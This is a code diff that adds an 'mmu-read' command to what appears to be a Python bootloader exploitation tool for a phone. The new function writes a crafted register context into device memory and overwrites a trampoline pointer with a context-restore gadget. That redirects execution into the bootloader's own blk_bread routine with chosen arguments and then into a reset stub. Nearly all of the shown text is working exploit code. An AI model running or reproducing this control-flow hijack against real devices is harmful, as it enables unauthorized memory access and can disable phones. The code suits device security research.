@@ -65,6 +65,8 @@ SPSR_EL1H_MASKED = field("context_frame", "spsr_el1h_masked")
 CTX_ADDR = field("context_frame", "stage_context")
 STACK_ADDR = field("context_frame", "stage_stack")
 MARKER_ADDR = field("context_frame", "marker_mailbox")
+RESET_STUB = field("gadgets", "reset_stub")
+BLK_BREAD = field("block_io", "blk_bread")
 
 
 def pkt(op, sub=0, args=()):
@@ -501,6 +503,43 @@ def action_blk_read(port, trace=False):
     return 0 if expected is not None and first == expected else 1
 
 
+def action_mmu_read(port, trace=False):
+    """MMU-on LK function call: blk_bread(BOOTLOADER -> 0xc5400000), then reset.
+
+    No custom code runs: CONTEXT_RESTORE erets straight into blk_bread with
+    x0..x3 from our frame and MMU on, and x30 is the reset stub.
+    """
+    session = Session(port, trace)
+    session.handshake()
+    ctx = bytearray(0x110)
+    for off, value in ((0x00, 0xC5400000), (0x08, 0), (0x10, 0x14000),
+                       (0x18, 0x200), (0xF0, RESET_STUB), (0xF8, STACK_ADDR),
+                       (0x100, BLK_BREAD), (0x108, SPSR_EL1H_MASKED)):
+        struct.pack_into("<Q", ctx, off, value)
+    session.enter_compressed()
+    cursor = 0
+    cursor = session.write_mem(cursor, CTX_ADDR, bytes(ctx))
+    cursor = session.write_mem(cursor, REPLY_PTR,
+                               struct.pack("<Q", CTX_ADDR)[:6])
+    session.reset_cursor()
+    print(f"[mmu] arm {TX_TRAMPOLINE:#x} <- {CONTEXT_RESTORE:#x}", flush=True)
+    try:
+        session.write_mem(0, TX_TRAMPOLINE,
+                          struct.pack("<Q", CONTEXT_RESTORE), raw=True)
+    except Exception:
+        pass
+    print("[mmu] trigger", flush=True)
+    try:
+        session.d.out(pkt(102, 0), timeout=5000)
+        print(f"[mmu] reply: {session.d.inp(8, timeout=8000).hex(' ')}",
+              flush=True)
+    except Exception as exc:
+        print(f"[mmu] transport ended: {type(exc).__name__}", flush=True)
+    print("[mmu] if the phone rebooted by itself, the MMU-on call worked",
+          flush=True)
+    return 0
+
+
 def main():
     ap = argparse.ArgumentParser(description=__doc__,
                                  formatter_class=argparse.RawDescriptionHelpFormatter)
@@ -517,6 +556,7 @@ def main():
     sub.add_parser("otp-scan")
     sub.add_parser("blk-write")
     sub.add_parser("blk-read")
+    sub.add_parser("mmu-read")
     read = sub.add_parser("read")
     read.add_argument("addr", type=lambda v: int(v, 0))
     read.add_argument("length", type=lambda v: int(v, 0))
@@ -540,6 +580,8 @@ def main():
             return action_blk_write(args.port, args.trace)
         if args.cmd == "blk-read":
             return action_blk_read(args.port, args.trace)
+        if args.cmd == "mmu-read":
+            return action_mmu_read(args.port, args.trace)
         if args.cmd == "marker":
             return action_marker(args.port, args.trace)
         return action_read(args.port, args.addr, args.length, args.compare,
